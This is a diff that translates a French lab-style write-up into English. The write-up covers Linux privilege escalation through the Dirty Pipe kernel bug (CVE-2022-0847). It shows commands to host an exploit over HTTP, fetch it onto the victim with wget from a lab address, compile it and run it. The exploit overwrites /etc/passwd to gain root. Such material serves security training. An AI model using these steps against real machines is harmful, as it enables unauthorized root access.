@@ -2,30 +2,30 @@
 icon: linux
 ---
 
-# DirtyPipe
+# Dirty Pipe
 
 {% hint style="info" %}
-La vulnérabilité **Dirty Pipe** (CVE-2022-0847) est un bug découvert dans le noyau Linux, qui permet à un utilisateur local non privilégié de modifier des fichiers système en cours d'exécution, y compris des fichiers protégés comme **/etc/passwd**. Cette vulnérabilité exploite un défaut dans la gestion des tuyaux (pipes) dans le noyau, ce qui permet à un processus de modifier un fichier tout en étant utilisé par un autre processus, y compris des fichiers en lecture seule ou en écriture par des utilisateurs privilégiés.
+**Dirty Pipe** (CVE-2022-0847) is a Linux kernel bug that allows a local unprivileged user to modify system files at runtime, including protected files such as **/etc/passwd**. This vulnerability exploits a flaw in kernel pipe handling, allowing a process to modify a file while being used by another process, including read-only files or files written by privileged users.
 {% endhint %}
 
-## Exploitation Dirty Pipe
+## Dirty Pipe Exploitation
 
 {% embed url="https://github.com/Arinerron/CVE-2022-0847-DirtyPipe-Exploit" %}
 
-Nous avons vérifié si la machine était vulnérable à l'exploitation DirtyPipe, un bug qui permet de modifier les fichiers système en cours d'exécution. Nous avons trouvé que la machine disposait de **gcc**, un compilateur C, disponible à l'emplacement `/usr/bin/gcc`.
+Check whether the machine is vulnerable to Dirty Pipe, a bug that can modify system files at runtime. We found **gcc**, a C compiler, available at `/usr/bin/gcc`.
 
 ```bash
 which gcc
 /usr/bin/gcc
 ```
 
-Ensuite, nous avons utilisé **Python3** pour transférer l'exploit depuis notre machine locale vers la machine cible. Sur notre machine locale, nous avons lancé un serveur HTTP pour héberger l'exploit :
+Use **Python3** to transfer the exploit from the local machine to the target. Start an HTTP server locally to host it:
 
 ```bash
 python3 -m http.server
 ```
 
-Sur la machine victime, nous avons téléchargé l'exploit :
+On the victim machine, we downloaded the exploit:
 
 ```bash
 wget http://10.10.14.4/exploit.c
@@ -33,24 +33,24 @@ wget http://10.10.14.4/exploit.c
 
 <figure><img src="../.gitbook/assets/image (1027).png" alt=""><figcaption></figcaption></figure>
 
-Une fois l'exploit récupéré, nous avons compilé le fichier C avec **gcc** :
+Once the exploit was recovered, we compiled the C file with **gcc**:
 
 ```bash
 gcc exploit.c -o exploit
 ```
 
 {% hint style="info" %}
-L'exploit modifie le fichier `/etc/passwd` en injectant un hash de mot de passe, et ajoute un utilisateur `aaron` avec un mot de passe spécifique, le tout pour permettre une élévation de privilèges.
+The exploit modifies the `/etc/passwd` file by injecting a password hash, and adds a `aaron` user with a specific password, all to allow privilege escalation.
 {% endhint %}
 
 <figure><img src="../.gitbook/assets/{05D94990-84EC-461B-BE38-3349B04D7B5F}.png" alt=""><figcaption></figcaption></figure>
 
-Finalement, il suffit d'exécuter le script :
+Finally, just run the script:
 
 ```bash
 ./exploit
 ```
 
-Cela nous permet d'obtenir un accès **`root`** à la machine
+This gives **`root`** access on the machine.
 
 <figure><img src="../.gitbook/assets/image (1028).png" alt=""><figcaption></figcaption></figure>
